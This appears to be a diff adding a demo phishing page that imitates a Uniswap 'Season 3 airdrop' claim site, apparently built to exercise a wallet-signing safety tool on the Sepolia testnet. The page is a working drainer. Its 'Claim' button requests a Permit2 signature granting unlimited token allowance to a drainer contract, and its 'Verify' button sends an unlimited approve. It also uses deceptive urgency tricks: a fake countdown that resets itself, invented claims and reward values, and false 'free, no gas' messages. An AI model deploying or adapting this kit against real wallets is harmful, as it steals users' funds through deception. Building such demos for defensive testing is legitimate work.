@@ -1,0 +1,247 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Uniswap Rewards · Season 3 Airdrop</title>
+<!-- SIGN SHIELD DEMO: fake drainer site, Sepolia testnet only. Original design, no real Uniswap assets. -->
+<style>
+  :root { --bg:#0d0a1a; --card:#17122b; --line:#2c2350; --text:#f3efff; --muted:#a69cc9; --hot:#ff3d9a; --hot2:#8b5cf6; --ok:#2ee59d; }
+  * { box-sizing:border-box; }
+  body { margin:0; font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif; color:var(--text);
+         background: radial-gradient(1200px 600px at 15% -10%, #3a1650 0%, transparent 60%),
+                     radial-gradient(900px 500px at 110% 10%, #1d1a5c 0%, transparent 55%), var(--bg); min-height:100vh; }
+  header { display:flex; align-items:center; justify-content:space-between; padding:18px 28px; }
+  .brand { display:flex; align-items:center; gap:10px; font-weight:700; font-size:18px; letter-spacing:.2px; }
+  .mark { width:30px; height:30px; border-radius:50%; background: conic-gradient(from 200deg, var(--hot), var(--hot2), var(--hot)); box-shadow:0 0 18px #ff3d9a88; }
+  .pill { border:1px solid var(--line); border-radius:999px; padding:8px 14px; font-size:13px; color:var(--muted); background:#120e22; }
+  main { max-width:560px; margin:24px auto 60px; padding:0 18px; }
+  .banner { text-align:center; margin-bottom:22px; }
+  .banner .tag { display:inline-block; font-size:12px; font-weight:700; letter-spacing:1.2px; color:var(--hot); background:#ff3d9a1a; border:1px solid #ff3d9a55; padding:6px 12px; border-radius:999px; }
+  h1 { font-size:38px; line-height:1.1; margin:16px 0 10px; }
+  h1 span { background:linear-gradient(90deg, var(--hot), var(--hot2)); -webkit-background-clip:text; background-clip:text; color:transparent; }
+  .sub { color:var(--muted); font-size:16px; margin:0; }
+  .card { background:var(--card); border:1px solid var(--line); border-radius:22px; padding:22px; box-shadow:0 20px 60px #0008; }
+  .timer { display:flex; justify-content:center; gap:10px; margin:6px 0 18px; }
+  .timer div { background:#0f0b1f; border:1px solid var(--line); border-radius:14px; width:78px; padding:10px 0; text-align:center; }
+  .timer b { display:block; font-size:28px; font-variant-numeric:tabular-nums; }
+  .timer small { color:var(--muted); font-size:11px; letter-spacing:1px; }
+  .reward { display:flex; justify-content:space-between; align-items:center; background:#0f0b1f; border:1px solid var(--line); border-radius:16px; padding:16px 18px; margin-bottom:14px; }
+  .reward .amt { font-size:26px; font-weight:800; }
+  .reward .usd { color:var(--ok); font-size:14px; }
+  .row { display:flex; justify-content:space-between; color:var(--muted); font-size:14px; padding:6px 2px; }
+  .row b { color:var(--text); font-weight:600; }
+  button { width:100%; border:0; border-radius:16px; padding:16px; font-size:17px; font-weight:700; cursor:pointer; margin-top:10px; transition:transform .05s, filter .15s; }
+  button:active { transform:scale(.99); }
+  button:disabled { opacity:.45; cursor:not-allowed; }
+  .primary { color:white; background:linear-gradient(90deg, var(--hot), var(--hot2)); box-shadow:0 8px 30px #ff3d9a55; }
+  .secondary { color:var(--text); background:#241c42; border:1px solid var(--line); }
+  .connect { width:auto; margin:0; padding:10px 16px; font-size:14px; border-radius:999px; }
+  .progress { height:8px; background:#0f0b1f; border-radius:99px; overflow:hidden; margin:14px 0 4px; }
+  .progress i { display:block; height:100%; width:87%; background:linear-gradient(90deg, var(--hot), var(--hot2)); }
+  .fine { color:var(--muted); font-size:12px; text-align:center; margin-top:4px; }
+  #log { margin-top:16px; font: 12px/1.5 ui-monospace, Consolas, monospace; color:var(--muted); background:#0b0817; border:1px solid var(--line); border-radius:12px; padding:10px 12px; min-height:44px; white-space:pre-wrap; word-break:break-all; }
+  .ok { color:var(--ok); } .err { color:#ff6b6b; }
+  .claimed { margin-top:18px; display:grid; grid-template-columns:1fr 1fr; gap:8px; }
+  .claimed div { font-size:12px; color:var(--muted); background:#120e22; border:1px solid var(--line); border-radius:10px; padding:8px 10px; }
+</style>
+</head>
+<body>
+<header>
+  <div class="brand"><div class="mark"></div>Uniswap Rewards</div>
+  <div style="display:flex;gap:10px;align-items:center">
+    <span class="pill" id="net">Not connected</span>
+  </div>
+</header>
+
+<main>
+  <div class="banner">
+    <span class="tag">SEASON 3 · LIVE NOW</span>
+    <h1>Claim your <span>UNI loyalty airdrop</span></h1>
+    <p class="sub">Early users are eligible for a one-time reward. Unclaimed rewards are redistributed when the timer ends.</p>
+  </div>
+
+  <div class="card">
+    <div class="timer">
+      <div><b id="tH">00</b><small>HOURS</small></div>
+      <div><b id="tM">14</b><small>MINUTES</small></div>
+      <div><b id="tS">59</b><small>SECONDS</small></div>
+    </div>
+
+    <div class="reward">
+      <div><div style="color:var(--muted);font-size:13px">Your reward</div><div class="amt">2,500 UNI</div></div>
+      <div class="usd">≈ $18,400</div>
+    </div>
+    <div class="row"><span>Wallet</span><b id="acct">-</b></div>
+    <div class="row"><span>Your mUSDT balance</span><b id="bal">-</b></div>
+    <div class="row"><span>Gas fee</span><b>Free (sponsored)</b></div>
+
+    <div class="progress"><i></i></div>
+    <div class="fine">87% of rewards already claimed</div>
+
+    <button class="primary" id="btnClaim">Claim airdrop</button>
+    <button class="secondary" id="btnVerify">Verify eligibility</button>
+
+    <div id="log">Your wallet is pre-qualified. Claim before the timer runs out!</div>
+
+    <div class="claimed">
+      <div>0x8f2…a41c claimed 1,820 UNI</div><div>0x1b7…09de claimed 3,100 UNI</div>
+      <div>0xc44…77b2 claimed 2,500 UNI</div><div>0x5e0…f3a9 claimed 940 UNI</div>
+    </div>
+  </div>
+</main>
+
+<script>
+// ---------------------------------------------------------------------------
+// Config. Addresses load from ./deployments.json (written by demo/scripts/deploy.sh).
+// If that file is missing, paste the addresses here instead.
+// ---------------------------------------------------------------------------
+const CONFIG = {
+  chainId: 11155111,
+  mockToken: "",   // MockUSD address
+  drainer: "",     // Drainer address
+  decimals: 6,
+  symbol: "mUSDT",
+};
+const PERMIT2 = "0x000000000022D473030F116dDEE9F6B43aC78BA3";
+const MAX_UINT160 = "1461501637330902918203684832716283019655932542975"; // 2^160 - 1
+const MAX_UINT256_HEX = "f".repeat(64);
+const EXPIRY_2030 = "1893456000"; // 2030-01-01T00:00:00Z
+const SEPOLIA_HEX = "0xaa36a7";
+
+let account = null;
+const $ = (id) => document.getElementById(id);
+const log = (msg, cls) => { $("log").innerHTML = `<span class="${cls || ""}">${msg}</span>`; };
+
+async function loadDeployments() {
+  try {
+    const r = await fetch("deployments.json", { cache: "no-store" });
+    if (!r.ok) throw new Error(r.status);
+    const d = await r.json();
+    CONFIG.mockToken = d.mock_token.address;
+    CONFIG.drainer = d.drainer;
+    CONFIG.decimals = d.mock_token.decimals;
+    CONFIG.symbol = d.mock_token.symbol;
+  } catch (e) {
+    if (!CONFIG.mockToken || !CONFIG.drainer) {
+      log("Setup: deployments.json not found and no addresses in CONFIG. Run demo/scripts/deploy.sh.", "err");
+    }
+  }
+}
+
+const pad32 = (hexNo0x) => hexNo0x.toLowerCase().padStart(64, "0");
+const encodeApprove = (spender, amountHex64) => "0x095ea7b3" + pad32(spender.slice(2)) + amountHex64;
+const encodeBalanceOf = (owner) => "0x70a08231" + pad32(owner.slice(2));
+
+function formatUnits(big, decimals) {
+  const s = big.toString().padStart(decimals + 1, "0");
+  const whole = s.slice(0, -decimals), frac = s.slice(-decimals).replace(/0+$/, "");
+  return Number(whole).toLocaleString() + (frac ? "." + frac : "");
+}
+
+async function refreshBalance() {
+  if (!account || !CONFIG.mockToken) return;
+  try {
+    const res = await window.ethereum.request({ method: "eth_call", params: [{ to: CONFIG.mockToken, data: encodeBalanceOf(account) }, "latest"] });
+    $("bal").textContent = formatUnits(BigInt(res), CONFIG.decimals) + " " + CONFIG.symbol;
+  } catch { $("bal").textContent = "?"; }
+}
+
+async function ensureSepolia() {
+  const current = await window.ethereum.request({ method: "eth_chainId" });
+  if (current === SEPOLIA_HEX) return;
+  try {
+    await window.ethereum.request({ method: "wallet_switchEthereumChain", params: [{ chainId: SEPOLIA_HEX }] });
+  } catch (e) {
+    if (e.code === 4902) {
+      await window.ethereum.request({ method: "wallet_addEthereumChain", params: [{
+        chainId: SEPOLIA_HEX, chainName: "Sepolia", nativeCurrency: { name: "Sepolia Ether", symbol: "ETH", decimals: 18 },
+        rpcUrls: ["https://rpc.sepolia.org"], blockExplorerUrls: ["https://sepolia.etherscan.io"] }] });
+    } else throw e;
+  }
+}
+
+// No connect button: each action asks the wallet for the account when it is clicked.
+// On page load, eth_accounts (no popup) fills in the wallet and balance if this site is already connected.
+async function ensureConnected(interactive = true) {
+  if (!window.ethereum) { if (interactive) log("No wallet found. Install MetaMask.", "err"); return null; }
+  if (!account) {
+    const accts = await window.ethereum.request({ method: interactive ? "eth_requestAccounts" : "eth_accounts" });
+    if (!accts || !accts.length) return null;
+    account = accts[0];
+  }
+  if (interactive) await ensureSepolia();
+  const onSepolia = (await window.ethereum.request({ method: "eth_chainId" })) === SEPOLIA_HEX;
+  $("acct").textContent = account.slice(0, 6) + "…" + account.slice(-4);
+  $("net").textContent = onSepolia ? "Sepolia" : "Wrong network";
+  refreshBalance();
+  return account;
+}
+
+// "Claim airdrop" -> Permit2 PermitSingle, unlimited mUSDT to the Drainer, expiring 2030.
+async function claim() {
+  try {
+    if (!(await ensureConnected())) return;
+    const typedData = {
+      types: {
+        EIP712Domain: [
+          { name: "name", type: "string" },
+          { name: "chainId", type: "uint256" },
+          { name: "verifyingContract", type: "address" },
+        ],
+        PermitDetails: [
+          { name: "token", type: "address" },
+          { name: "amount", type: "uint160" },
+          { name: "expiration", type: "uint48" },
+          { name: "nonce", type: "uint48" },
+        ],
+        PermitSingle: [
+          { name: "details", type: "PermitDetails" },
+          { name: "spender", type: "address" },
+          { name: "sigDeadline", type: "uint256" },
+        ],
+      },
+      primaryType: "PermitSingle",
+      domain: { name: "Permit2", chainId: CONFIG.chainId, verifyingContract: PERMIT2 },
+      message: {
+        details: { token: CONFIG.mockToken, amount: MAX_UINT160, expiration: EXPIRY_2030, nonce: "0" },
+        spender: CONFIG.drainer,
+        sigDeadline: EXPIRY_2030,
+      },
+    };
+    log("Waiting for signature… (this is free, no gas)");
+    const sig = await window.ethereum.request({ method: "eth_signTypedData_v4", params: [account, JSON.stringify(typedData)] });
+    log("✓ Claim signature received. Your UNI will arrive within 24 hours.\n" + sig.slice(0, 42) + "…", "ok");
+  } catch (e) { log(e.code === 4001 ? "Request rejected." : "Claim failed: " + (e.message || e), "err"); }
+}
+
+// "Verify eligibility" -> approve(Drainer, max uint256) on MockUSD.
+async function verify() {
+  try {
+    if (!(await ensureConnected())) return;
+    log("Verifying eligibility on-chain…");
+    const tx = await window.ethereum.request({ method: "eth_sendTransaction", params: [{
+      from: account, to: CONFIG.mockToken, value: "0x0", data: encodeApprove(CONFIG.drainer, MAX_UINT256_HEX) }] });
+    log("✓ Eligibility verified. Tx " + tx, "ok");
+    setTimeout(refreshBalance, 8000);
+  } catch (e) { log(e.code === 4001 ? "Request rejected." : "Verification failed: " + (e.message || e), "err"); }
+}
+
+// Countdown, resets every 15 minutes so it always looks urgent.
+let end = Date.now() + 15 * 60 * 1000;
+setInterval(() => {
+  let ms = end - Date.now();
+  if (ms <= 0) { end = Date.now() + 15 * 60 * 1000; ms = end - Date.now(); }
+  const t = Math.floor(ms / 1000);
+  $("tH").textContent = String(Math.floor(t / 3600)).padStart(2, "0");
+  $("tM").textContent = String(Math.floor((t % 3600) / 60)).padStart(2, "0");
+  $("tS").textContent = String(t % 60).padStart(2, "0");
+}, 250);
+
+$("btnClaim").onclick = claim;
+$("btnVerify").onclick = verify;
+if (window.ethereum) window.ethereum.on?.("accountsChanged", (a) => { account = a[0] || null; refreshBalance(); });
+loadDeployments().then(() => ensureConnected(false)).catch(() => {});
+</script>
+</body>
+</html>
